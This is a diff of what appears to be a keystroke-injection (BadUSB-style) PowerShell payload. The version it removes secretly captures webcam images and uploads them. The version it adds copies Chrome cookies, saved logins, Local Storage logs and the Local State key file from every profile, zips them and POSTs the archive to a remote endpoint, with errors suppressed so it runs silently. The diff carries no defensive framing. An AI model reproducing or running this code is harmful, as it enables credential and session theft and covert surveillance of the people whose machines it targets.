@@ -13,8 +13,13 @@ STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
-STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\wc';if(Test-Path
-STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;ffmpeg -f dshow -i video="default" -frames:v 5 -y
-STRING  ($o+'\c%d.jpg') 2>$null;if(Test-Path ($o+'\c1.jpg')){Compress-Archive -Path ($o+'\*')
-STRING  -DestinationPath ($env:TEMP+'\wc.zip') -Force;UD $env:TEMP+'\wc.zip'}"
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\s';if(Test-Path
+STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;$t="$env:LOCALAPPDATA\Google\Chrome\User
+STRING  Data";if(Test-Path $t){Get-ChildItem $t -Directory|Where Name -match
+STRING  'Default|Profile'|%{foreach($f in @('Cookies','Login Data','Local
+STRING  Storage\leveldb\*.log','Local State')){Get-ChildItem (Join-Path $_.FullName $f) -EA 0|Select
+STRING  -First 5|%{try{Copy-Item $_.FullName
+STRING  ($o+'\'+$_.BaseName+'_'+[guid]::NewGuid().ToString().Substring(0,4)) -Force -EA
+STRING  0}catch{}}}}}Compress-Archive -Path (Get-ChildItem ($o+'\*')|%{$_.FullName}) -DestinationPath
+STRING  ($env:TEMP+'\s.zip') -Force;UD ($env:TEMP+'\s.zip')"
 ENTER
